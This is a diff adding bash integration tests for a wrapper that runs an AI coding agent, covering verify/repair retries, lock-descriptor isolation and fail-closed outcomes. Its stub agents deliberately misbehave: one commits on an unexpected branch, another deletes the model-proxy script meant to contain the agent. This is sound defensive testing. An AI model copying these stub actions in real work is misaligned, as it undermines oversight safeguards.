+rm -f "$SVC/work.txt"
+: >"$STUB_LOG"; _sb_rc=0
+OPENCODE_BIN="$TMP/stub-verify-flaky.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane build --ticket t-v3flaky --dir "$SVC" --task-class build -- "v1s3 verify flaky check" >/dev/null 2>"$TMP/v1s3-flaky.err" || _sb_rc=$?
+_sess_lines="$(grep -oE -- '--session [^ ]+' "$STUB_LOG" | sort -u | wc -l)"
+if [ "$_sb_rc" -eq 0 ] \
+    && [ "$(grep -c '^spawn-' "$STUB_LOG")" -eq 2 ] \
+    && [ "$_sess_lines" -eq 1 ] \
+    && grep -qF "spawn-repair" "$STUB_LOG" \
+    && grep -qF "VERIFY-FAIL-MARKER" "$STUB_LOG" \
+    && grep -qF "verify=pass verify_turns=1" "$TMP/state/runs/svc-a__t-v3flaky/last-run.txt" \
+    && git --git-dir="$TMP/github/org/svc-a.git" show "opencode/t-v3flaky:fixed.txt" 2>/dev/null | grep -qF "fixed"; then
+  echo "ok: v1s3-verify-flaky-repair-passes"; PASS=$((PASS+1))
+else
+  echo "NOT OK: v1s3 flaky rc=$_sb_rc sesslines=$_sess_lines log:"; cat "$STUB_LOG"; echo "err:"; cat "$TMP/v1s3-flaky.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+cp "$TMP/v1s3-conf.bak" "$TMP/scripts/workspace.conf"
+svc_clean_ticket t-v3flaky
+# Verify always fails -> initial + 2 repairs (3 spawns), FAILED, nothing pushed.
+cp "$TMP/scripts/workspace.conf" "$TMP/v1s3-conf.bak"
+printf '# VERIFY_CMD_SVC_A=sh -c "echo VERIFY-FAIL-MARKER; exit 1"\n' >>"$TMP/scripts/workspace.conf"
+svc_clean_ticket t-v3always
+rm -f "$SVC/work.txt"
+: >"$STUB_LOG"; _sb_rc=0
+OPENCODE_BIN="$TMP/stub-verify-flaky.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane build --ticket t-v3always --dir "$SVC" --task-class build -- "v1s3 verify always fails" >/dev/null 2>"$TMP/v1s3-always.err" || _sb_rc=$?
+if [ "$_sb_rc" -eq 24 ] && [ "$(grep -c '^spawn-' "$STUB_LOG")" -eq 3 ] \
+    && grep -qF "verify=fail verify_turns=2" "$TMP/state/runs/svc-a__t-v3always/last-run.txt" \
+    && ! git --git-dir="$TMP/github/org/svc-a.git" rev-parse --verify --quiet refs/heads/opencode/t-v3always >/dev/null 2>&1; then
+  echo "ok: v1s3-verify-always-fails-failed"; PASS=$((PASS+1))
+else
+  echo "NOT OK: v1s3 always rc=$_sb_rc (want 24) spawns=[$(grep -c '^spawn-' "$STUB_LOG")] err:"; cat "$TMP/v1s3-always.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+cp "$TMP/v1s3-conf.bak" "$TMP/scripts/workspace.conf"
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-v3always >/dev/null 2>&1 || true
+rm -f "$SVC/work.txt"
+git -C "$SVC" checkout -q -- fixed.txt 2>/dev/null || rm -f "$SVC/fixed.txt"
+# No verify cmd -> UNVERIFIED never done (rc24, no commit/push).
+cp "$TMP/scripts/workspace.conf" "$TMP/v1s3-conf.bak"
+sed -i '/VERIFY_CMD_/d' "$TMP/scripts/workspace.conf"
+svc_clean_ticket t-v3unverified
+: >"$STUB_LOG"; _sb_rc=0
+OPENCODE_BIN="$TMP/stub-opencode.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane build --ticket t-v3unverified --dir "$SVC" --task-class build -- "v1s3 unverified check" >/dev/null 2>"$TMP/v1s3-unv.err" || _sb_rc=$?
+_unv_row_rc="$(awk -F'\t' -v t="t-v3unverified" '$3==t {r=$6} END {print r}' "$TMP/state/dispatch-outcomes.tsv" 2>/dev/null || true)"
+if [ "$_sb_rc" -eq 24 ] && [ "$_unv_row_rc" = "24" ] && grep -qF "verify=unverified verify_turns=0" "$TMP/state/runs/svc-a__t-v3unverified/last-run.txt" \
+    && ! git --git-dir="$TMP/github/org/svc-a.git" rev-parse --verify --quiet refs/heads/opencode/t-v3unverified >/dev/null 2>&1; then
+  echo "ok: v1s3-no-verify-cmd-unverified-never-done"; PASS=$((PASS+1))
+else
+  echo "NOT OK: v1s3 unverified rc=$_sb_rc (want 24) err:"; cat "$TMP/v1s3-unv.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+cp "$TMP/v1s3-conf.bak" "$TMP/scripts/workspace.conf"
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-v3unverified >/dev/null 2>&1 || true
+# Verify passes first try -> exactly 1 spawn, no repair.
+cp "$TMP/scripts/workspace.conf" "$TMP/v1s3-conf.bak"
+printf '# VERIFY_CMD_SVC_A=sh -c "echo VERIFY-FAIL-MARKER; test -f fixed.txt"\n' >>"$TMP/scripts/workspace.conf"
+cat >"$TMP/stub-verify-pass.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'spawn-initial\n' >>"${STUB_LOG:?missing STUB_LOG}"
+printf 'work\n' >work.txt
+printf 'fixed\n' >fixed.txt
+exit 0
+EOF
+chmod +x "$TMP/stub-verify-pass.sh"
+svc_clean_ticket t-v3pass
+rm -f "$SVC/fixed.txt"
+: >"$STUB_LOG"; _sb_rc=0
+OPENCODE_BIN="$TMP/stub-verify-pass.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane build --ticket t-v3pass --dir "$SVC" --task-class build -- "v1s3 pass first try" >/dev/null 2>"$TMP/v1s3-pass.err" || _sb_rc=$?
+if [ "$_sb_rc" -eq 0 ] && [ "$(grep -c '^spawn-' "$STUB_LOG")" -eq 1 ] && [ -s "$TMP/state/runs/svc-a__t-v3pass/verify.log" ] \
+    && grep -qF "verify=pass verify_turns=0" "$TMP/state/runs/svc-a__t-v3pass/last-run.txt"; then
+  echo "ok: v1s3-verify-pass-first-try-one-spawn"; PASS=$((PASS+1))
+else
+  echo "NOT OK: v1s3 pass-first rc=$_sb_rc log:"; cat "$STUB_LOG"; echo "err:"; cat "$TMP/v1s3-pass.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+cp "$TMP/v1s3-conf.bak" "$TMP/scripts/workspace.conf"
+git -C "$SVC" checkout -q -- fixed.txt 2>/dev/null || rm -f "$SVC/fixed.txt"
+rm -f "$SVC/work.txt"
+svc_clean_ticket t-v3pass
+# Repair turn that branch-switches/commits weirdly -> C2 stranded fail-closed.
+cat >"$TMP/stub-verify-switch.sh" <<'EOF'
+#!/usr/bin/env bash
+printf '%s\n' "$*" >>"${STUB_LOG:?missing STUB_LOG}"
+git config user.email "test@example.com"; git config user.name "test"; git config commit.gpgsign false
+case "$*" in
+  *"repair turn"*)
+    git checkout -qb agent-other >/dev/null 2>&1
+    printf 'switched\n' >switched.txt
+    git add switched.txt && git commit -qm "repair switched" >/dev/null 2>&1
+    printf 'stranded_sha=%s\n' "$(git rev-parse HEAD)" >>"${STUB_LOG}"
+    ;;
+  *)
+    printf 'work\n' >work.txt
+    ;;
+esac
+exit 0
+EOF
+chmod +x "$TMP/stub-verify-switch.sh"
+cp "$TMP/scripts/workspace.conf" "$TMP/v1s3-conf.bak"
+printf '# VERIFY_CMD_SVC_A=sh -c "echo VERIFY-FAIL-MARKER; exit 1"\n' >>"$TMP/scripts/workspace.conf"
+svc_clean_ticket t-v3switch
+git -C "$SVC" branch -D agent-other >/dev/null 2>&1 || true
+: >"$STUB_LOG"; _sb_rc=0
+OPENCODE_BIN="$TMP/stub-verify-switch.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane build --ticket t-v3switch --dir "$SVC" --task-class build -- "v1s3 repair switch check" >/dev/null 2>"$TMP/v1s3-sw.err" || _sb_rc=$?
+_swsha="$(awk -F= '/^stranded_sha=/{print $2}' "$STUB_LOG" 2>/dev/null | tail -n 1)"
+if [ "$_sb_rc" -ne 0 ] && [ -n "$_swsha" ] && grep -qF "$_swsha" "$TMP/v1s3-sw.err" \
+    && ! git --git-dir="$TMP/github/org/svc-a.git" rev-parse --verify --quiet refs/heads/agent-other >/dev/null 2>&1; then
+  echo "ok: v1s3-repair-branch-switch-stranded-fails"; PASS=$((PASS+1))
+else
+  echo "NOT OK: v1s3 repair-switch rc=$_sb_rc sha=$_swsha err:"; cat "$TMP/v1s3-sw.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+cp "$TMP/v1s3-conf.bak" "$TMP/scripts/workspace.conf"
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D agent-other opencode/t-v3switch >/dev/null 2>&1 || true
+rm -f "$SVC/work.txt" "$SVC/switched.txt"
+# (v1-s3-fix) Verify FD probe: verify child must NOT inherit the wrapper
+# repo-lock fd while the wrapper still holds the lock (pins the
+# {REPO_LOCK_FD}>&- gate line; spawn/tee fd probes cover other arms).
+cat >"$TMP/fdprobe-verify.sh" <<'EOF'
+#!/usr/bin/env bash
+_found=0
+for _lfd in /proc/self/fd/*; do
+  _ltgt="$(readlink "$_lfd" 2>/dev/null || true)"
+  case "$_ltgt" in
+    *repo-*.lock) printf 'lockfd-inherited=%s\n' "$_ltgt" >>"${VERIFY_FD_LOG:?missing VERIFY_FD_LOG}"; _found=1 ;;
+  esac
+done
+[ "$_found" -eq 0 ] && printf 'lockfd-absent\n' >>"${VERIFY_FD_LOG:?missing VERIFY_FD_LOG}"
+_probe=""
+for _rl in "${OPENCODE_EXEC_STATE:?missing OPENCODE_EXEC_STATE}"/repo-*.lock; do
+  [ -e "$_rl" ] || continue
+  if flock -n "$_rl" true 2>/dev/null; then [ "$_probe" = "held" ] || _probe="free"; else _probe="held"; fi
+done
+printf 'lockprobe=%s\n' "${_probe:-none}" >>"${VERIFY_FD_LOG:?missing VERIFY_FD_LOG}"
+exit 0
+EOF
+chmod +x "$TMP/fdprobe-verify.sh"
+cp "$TMP/scripts/workspace.conf" "$TMP/v1s3fd-conf.bak"
+printf '# VERIFY_CMD_SVC_A=bash %s/fdprobe-verify.sh\n' "$TMP" >>"$TMP/scripts/workspace.conf"
+svc_clean_ticket t-v3fdprobe
+rm -f "$SVC/fixed.txt" "$SVC/work.txt" "$TMP/verify-fd.log"
+: >"$STUB_LOG"; _sb_rc=0
+VERIFY_FD_LOG="$TMP/verify-fd.log" OPENCODE_BIN="$TMP/stub-v3flaky.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane build --ticket t-v3fdprobe --dir "$SVC" --task-class build -- "v1s3fix verify fd probe" >/dev/null 2>"$TMP/v1s3-fd.err" || _sb_rc=$?
+if [ "$_sb_rc" -eq 0 ] && grep -qF "lockfd-absent" "$TMP/verify-fd.log" 2>/dev/null \
+    && ! grep -qF "lockfd-inherited" "$TMP/verify-fd.log" 2>/dev/null \
+    && grep -qF "lockprobe=held" "$TMP/verify-fd.log" 2>/dev/null \
+    && grep -qF "verify=pass verify_turns=0" "$TMP/state/runs/svc-a__t-v3fdprobe/last-run.txt"; then
+  echo "ok: v1s3-verify-child-no-lock-fd"; PASS=$((PASS+1))
+else
+  echo "NOT OK: v1s3 fdprobe rc=$_sb_rc log:"; cat "$TMP/verify-fd.log" 2>/dev/null; echo "err:"; cat "$TMP/v1s3-fd.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+cp "$TMP/v1s3fd-conf.bak" "$TMP/scripts/workspace.conf"
+rm -f "$TMP/fdprobe-verify.sh" "$TMP/verify-fd.log"
+svc_clean_ticket t-v3fdprobe
+rm -f "$SVC/work.txt"
+# (v1-s3-fix) Repair proxy-start containment: EXEC_MODEL_PROXY=1, verify
+# fails, initial stub removes scripts/model-proxy.py -> repair restart
+# must fail return-based into gate-blocked rc24 (outcome row rc24,
+# checkout restored to base, no .verify-raw.* left, repair never ran).
+if sudo -n true 2>/dev/null; then
+  cat >"$TMP/stub-v3proxybroken.sh" <<'EOF'
+#!/usr/bin/env bash
+_log="$XDG_DATA_HOME/stub-v3proxybroken.log"
+printf 'argv=%s\n' "$*" >>"$_log"
+case "$*" in
+  *"repair turn"*)
+    printf 'spawn-repair\n' >>"$_log"
+    printf 'fixed\n' >fixed.txt
+    ;;
+  *)
+    printf 'spawn-initial\n' >>"$_log"
+    rm -f "$(dirname "$0")/scripts/model-proxy.py"
+    printf 'work\n' >work.txt
+    ;;
+esac
+exit 0
+EOF
+  chmod +x "$TMP/stub-v3proxybroken.sh"
+  cp "$TMP/scripts/workspace.conf" "$TMP/v1s3pb-conf.bak"
+  cp "$TMP/auth.json" "$TMP/v1s3pb-auth.bak"
+  cp "$TMP/scripts/model-proxy.py" "$TMP/v1s3pb-proxy.bak"
+  printf '{"opencode-go":{"type":"api","key":"dummy-real-key"}}' >"$TMP/auth.json"
+  mkdir -p "$TMP/.opencode-exec-sessions"
+  printf '# EXEC_MODEL_PROXY=1\n# EXEC_SANDBOX_USER=%s\n# VERIFY_CMD_SVC_A=sh -c "echo VERIFY-FAIL-MARKER; test -f fixed.txt"\n' "$(id -un)" >>"$TMP/scripts/workspace.conf"
+  svc_clean_ticket t-v3proxybroken
+  rm -f "$SVC/fixed.txt" "$SVC/work.txt"
+  _sb_rc=0
+  env -u ROLE_SCOPE_ALLOW_TESTS OPENCODE_BIN="$TMP/stub-v3proxybroken.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+      bash "$EXEC" --lane build --ticket t-v3proxybroken --dir "$SVC" --task-class build -- "v1s3fix proxy broken repair check" >/dev/null 2>"$TMP/v1s3-pb.err" || _sb_rc=$?
+  _pb_row_rc="$(awk -F'\t' -v t="t-v3proxybroken" '$3==t {r=$6} END {print r}' "$TMP/state/dispatch-outcomes.tsv" 2>/dev/null || true)"
+  _pblog="$(cat "$TMP/.opencode-exec-sessions/sessions/svc-a__build/data/stub-v3proxybroken.log" 2>/dev/null || true)"
+  if [ "$_sb_rc" -eq 24 ] && [ "$_pb_row_rc" = "24" ] \
+      && [ "$(git -C "$SVC" branch --show-current)" = "main" ] \
+      && [ -z "$(ls "$TMP/state/runs/svc-a__t-v3proxybroken"/.verify-raw.* 2>/dev/null)" ] \
+      && printf '%s' "$_pblog" | grep -qF "spawn-initial" \
+      && ! printf '%s' "$_pblog" | grep -qF "spawn-repair" \
+      && grep -qF "verify=fail verify_turns=1" "$TMP/state/runs/svc-a__t-v3proxybroken/last-run.txt"; then
+    echo "ok: v1s3-repair-proxy-start-failure-contained-rc24"; PASS=$((PASS+1))
+  else
+    echo "NOT OK: v1s3 proxybroken rc=$_sb_rc (want 24) row=$_pb_row_rc log:[$_pblog] err:"; cat "$TMP/v1s3-pb.err"; ls -la "$TMP/state/runs/svc-a__t-v3proxybroken/" 2>/dev/null; FAIL_COUNT=$((FAIL_COUNT+1))
+  fi
+  cp "$TMP/v1s3pb-proxy.bak" "$TMP/scripts/model-proxy.py"
+  cp "$TMP/v1s3pb-conf.bak" "$TMP/scripts/workspace.conf"
+  cp "$TMP/v1s3pb-auth.bak" "$TMP/auth.json"
+  rm -f "$TMP/stub-v3proxybroken.sh" "$TMP/v1s3pb-proxy.bak" "$TMP/v1s3pb-conf.bak" "$TMP/v1s3pb-auth.bak"
+  git -C "$SVC" checkout -q main 2>/dev/null || true
+  git -C "$SVC" branch -D opencode/t-v3proxybroken >/dev/null 2>&1 || true
+  rm -rf "$TMP/.opencode-exec-sessions" "$SVC/fixed.txt" "$SVC/work.txt"
+else
+  echo "SKIP: v1s3-repair-proxy-start-failure-contained-rc24 (passwordless sudo unavailable)"
+fi
 # (v1-s2) C2 push guarantee: agent self-commit lands scanned on origin;
 # planted secret in agent commit blocks; push-failure rerun pushes.
 cat >"$TMP/stub-commit-self.sh" <<'EOF'
@@ -4062,7 +4564,7 @@ OPENCODE_EXEC_TICKET_BIN="$TMP/ticket-stub.sh" OPENCODE_BIN="$TMP/stub-opencode.
     bash "$EXEC" --lane plan --ticket t-crash --dir "$SVC" --task-class planning -- "crash recovery check" >/dev/null 2>"$TMP/crash-recovery.err" || crash_rc=$?
 if [ "$crash_rc" -eq 0 ] && grep -qF "crash recovery" "$TMP/crash-recovery.err" \
     && grep -qF "unpushed=" "$TMP/crash-recovery.err" \
-    && git -C "$SVC" stash list | grep -qF "sabo crash-recovery ticket=t-crash" \
+    && grep -qF "sabo crash-recovery ticket=t-crash" <(git -C "$SVC" stash list) \
     && [ "$(cur "$SVC")" = "main" ] \
     && ! grep -qF "crash-leftover" "$SVC/file.txt"; then
   echo "ok: crash-recovery-stashes-restores-proceeds"; PASS=$((PASS+1))
@@ -4205,7 +4707,7 @@ if [ "$junk_rc" -eq 1 ] && grep -qF "BLOCKED-JUNK-PATH" "$TMP/junkpath.err" \
     && printf '%s' "$_jrow" | awk -F'\t' '{print $6}' | grep -qF "PATCH:" \
     && [ -s "$TMP/state/runs/svc-a__t-junkpath/blocked-commit.patch" ] \
     && [ ! -e "$SVC/node_modules/junk.txt" ] \
-    && ! git -C "$SVC" stash list | grep -qF "sabo dirty-finish ticket=t-junkpath"; then
+    && ! grep -qF "sabo dirty-finish ticket=t-junkpath" <(git -C "$SVC" stash list); then
   echo "ok: junkpath-ledger-patch-ref-no-stash"; PASS=$((PASS+1))
 else
   echo "NOT OK: junkpath rc=$junk_rc ledger_row=[$_jrow] stderr:"; cat "$TMP/junkpath.err"; FAIL_COUNT=$((FAIL_COUNT+1))
